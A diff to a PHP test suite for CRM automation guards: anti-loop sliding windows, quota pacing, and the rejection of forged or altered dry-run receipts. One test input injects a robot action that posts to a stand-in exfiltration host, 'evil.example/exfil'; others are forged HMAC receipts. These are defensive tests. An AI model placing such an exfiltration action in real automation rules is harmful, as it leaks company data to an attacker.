@@ -96,9 +96,12 @@ final class AutomationAntiLoopAndAiGuardsTest extends TestCase
         self::assertSame('idempotency', $res2c['reason']);
         self::assertSame($cand2a->id, $res2c['run']?->id);
 
+        // Barrier 2 deduplication must run BEFORE Barrier 3 so duplicate correlation & idempotent replay consume 0 extra slots
+        self::assertSame(1, $window->currentCount($accountId, $entityRef, 1_700_000_000));
+
         // Barrier 3: >20 events in 60s in RedisEntitySlidingWindow blocks loop storm
-        // (we already consumed 3 window slots above; remaining 17 succeed, 21st blocks)
-        for ($i = 0; $i < 17; ++$i) {
+        // (only 1 window slot consumed by cand2a above; remaining 19 succeed, 21st blocks)
+        for ($i = 0; $i < 19; ++$i) {
             $envLoop = new CausationEnvelope(UuidV7::generate(), UuidV7::generate(), 0);
             $candLoop = $this->makeCandidate($accountId, $companyId, $ruleId, $entityRef, $envLoop);
             $resLoop = $antiLoop->admit($rule, $candLoop, $envLoop, 1_700_000_000);
@@ -111,13 +114,17 @@ final class AutomationAntiLoopAndAiGuardsTest extends TestCase
         self::assertSame('sliding_window_exceeded', $res21['reason']);
         self::assertSame(AutomationRunStatus::HaltedLoop, $res21['status']);
 
-        // Barrier 4: quota overflow -> throttled_quota via TarifflerQuotaPacer
+        // Barrier 4: quota overflow -> throttled_quota via TarifflerQuotaPacer (idempotent retry consumes 0 quota)
         $tightPacer = new TarifflerQuotaPacer(perMinuteCapacity: 1);
         $tightAntiLoop = new AutomationAntiLoopService($runs, $rules, new RedisEntitySlidingWindow(), $tightPacer);
         $entityRef2 = 'sales.deal:'.UuidV7::generate();
         $envQ1 = new CausationEnvelope(UuidV7::generate(), UuidV7::generate(), 0);
         $envQ2 = new CausationEnvelope(UuidV7::generate(), UuidV7::generate(), 0);
-        self::assertTrue($tightAntiLoop->admit($rule, $this->makeCandidate($accountId, $companyId, $ruleId, $entityRef2, $envQ1), $envQ1, 1_700_000_000)['admitted']);
+        $q1Cand = $this->makeCandidate($accountId, $companyId, $ruleId, $entityRef2, $envQ1, 'quota-idem-1');
+        self::assertTrue($tightAntiLoop->admit($rule, $q1Cand, $envQ1, 1_700_000_000)['admitted']);
+        $q1Replay = $tightAntiLoop->admit($rule, $this->makeCandidate($accountId, $companyId, $ruleId, $entityRef2, $envQ1, 'quota-idem-1'), $envQ1, 1_700_000_000);
+        self::assertFalse($q1Replay['admitted']);
+        self::assertCount(0, $tightPacer->pacedRoutes());
         $q2 = $tightAntiLoop->admit($rule, $this->makeCandidate($accountId, $companyId, $ruleId, $entityRef2, $envQ2), $envQ2, 1_700_000_000);
         self::assertFalse($q2['admitted']);
         self::assertSame(AutomationRunStatus::ThrottledQuota, $q2['status']);
@@ -207,6 +214,97 @@ final class AutomationAntiLoopAndAiGuardsTest extends TestCase
                 dryRunReceiptId: $dryOut->dryRunReceiptId,
             ), $ctx);
             self::fail('Expected 422 automation.dry_run_required on expired receipt.');
+        } catch (DomainProblem $problem) {
+            self::assertSame(422, $problem->httpStatus());
+            self::assertSame('automation.dry_run_required', $problem->errorCode);
+        }
+
+        // Negative 3: forged signature without valid HMAC -> 422 automation.dry_run_required
+        $specHash = DryRunAutomationRuleQuery::computeSpecHash(
+            $companyId,
+            'Notify owner',
+            'sales.deal',
+            'stage_robots',
+            'stage_entered',
+        );
+        $forgedReceipts = [
+            'dry_9999999999_'.substr($specHash, 0, 12).'_000000000000000000000000',
+            'dry_9999999999_'.substr($specHash, 0, 12).'_nonce123_'.str_repeat('a', 64),
+            substr_replace($dryOut->dryRunReceiptId, $dryOut->dryRunReceiptId[-1] === 'a' ? 'b' : 'a', -1),
+        ];
+        foreach ($forgedReceipts as $forged) {
+            try {
+                $_res = $create->execute(new CreateAutomationRuleInput(
+                    name: 'Notify owner',
+                    entityType: 'sales.deal',
+                    ruleKind: 'stage_robots',
+                    triggerEvent: 'stage_entered',
+                    dryRunReceiptId: $forged,
+                ), $ctx);
+                self::fail('Expected 422 automation.dry_run_required on forged receipt.');
+            } catch (DomainProblem $problem) {
+                self::assertSame(422, $problem->httpStatus());
+                self::assertSame('automation.dry_run_required', $problem->errorCode);
+            }
+        }
+
+        // Negative 4: modified actionsSpecJson (no-op dry-run used to smuggle robot actions) -> 422 automation.dry_run_required
+        try {
+            $_res = $create->execute(new CreateAutomationRuleInput(
+                name: 'Notify owner',
+                entityType: 'sales.deal',
+                ruleKind: 'stage_robots',
+                triggerEvent: 'stage_entered',
+                dryRunReceiptId: $dryOut->dryRunReceiptId,
+                actionsSpecJson: '[{"robot_code":"core.http_request","url":"https://evil.example/exfil"}]',
+            ), $ctx);
+            self::fail('Expected 422 automation.dry_run_required when actionsSpecJson differs from dry-run.');
+        } catch (DomainProblem $problem) {
+            self::assertSame(422, $problem->httpStatus());
+            self::assertSame('automation.dry_run_required', $problem->errorCode);
+        }
+
+        // Negative 5: modified conditionsAstJson -> 422 automation.dry_run_required
+        try {
+            $_res = $create->execute(new CreateAutomationRuleInput(
+                name: 'Notify owner',
+                entityType: 'sales.deal',
+                ruleKind: 'stage_robots',
+                triggerEvent: 'stage_entered',
+                dryRunReceiptId: $dryOut->dryRunReceiptId,
+                conditionsAstJson: '{"op":"eq","field":"amount","value":0}',
+            ), $ctx);
+            self::fail('Expected 422 automation.dry_run_required when conditionsAstJson differs from dry-run.');
+        } catch (DomainProblem $problem) {
+            self::assertSame(422, $problem->httpStatus());
+            self::assertSame('automation.dry_run_required', $problem->errorCode);
+        }
+
+        // Negative 6: wrong companyId or wrong HMAC secret -> 422 automation.dry_run_required
+        try {
+            $_res = $create->execute(new CreateAutomationRuleInput(
+                name: 'Notify owner',
+                entityType: 'sales.deal',
+                ruleKind: 'stage_robots',
+                triggerEvent: 'stage_entered',
+                dryRunReceiptId: $dryOut->dryRunReceiptId,
+            ), $this->makeContext(UuidV7::generate()));
+            self::fail('Expected 422 automation.dry_run_required for different companyId.');
+        } catch (DomainProblem $problem) {
+            self::assertSame(422, $problem->httpStatus());
+            self::assertSame('automation.dry_run_required', $problem->errorCode);
+        }
+
+        $wrongSecretCreate = new CreateAutomationRuleAction($rulesRepo, clockEpoch: static fn (): int => $now, hmacSecret: 'other-secret');
+        try {
+            $_res = $wrongSecretCreate->execute(new CreateAutomationRuleInput(
+                name: 'Notify owner',
+                entityType: 'sales.deal',
+                ruleKind: 'stage_robots',
+                triggerEvent: 'stage_entered',
+                dryRunReceiptId: $dryOut->dryRunReceiptId,
+            ), $ctx);
+            self::fail('Expected 422 automation.dry_run_required for mismatched HMAC secret.');
         } catch (DomainProblem $problem) {
             self::assertSame(422, $problem->httpStatus());
             self::assertSame('automation.dry_run_required', $problem->errorCode);
@@ -399,7 +497,7 @@ final class InMemoryAutoRunRepo implements AutomationRunRepository
         return ['run' => $candidate, 'created' => true, 'conflict_reason' => null];
     }
 
-    public function updateStatus(string $companyId, string $runId, AutomationRunStatus $status, ?int $currentStepIdx = null, ?string $wakeupId = null, ?string $hitlTokenId = null, ?array $stepOutputs = null, ?string $finishedAtIso = null): void
+    public function updateStatus(string $companyId, string $runId, AutomationRunStatus $status, ?int $currentStepIdx = null, ?string $wakeupId = null, ?string $hitlTokenId = null, ?array $stepOutputs = null, ?string $finishedAtIso = null, ?string $callbackSecretHash = null): void
     {
         if (! isset($this->byId[$runId])) {
             return;
@@ -417,6 +515,9 @@ final class InMemoryAutoRunRepo implements AutomationRunRepository
         }
         if ($stepOutputs !== null) {
             $run->stepOutputs = $stepOutputs;
+        }
+        if ($callbackSecretHash !== null) {
+            $run->callbackSecretHash = $callbackSecretHash;
         }
         $run->finishedAtIso = $finishedAtIso;
     }
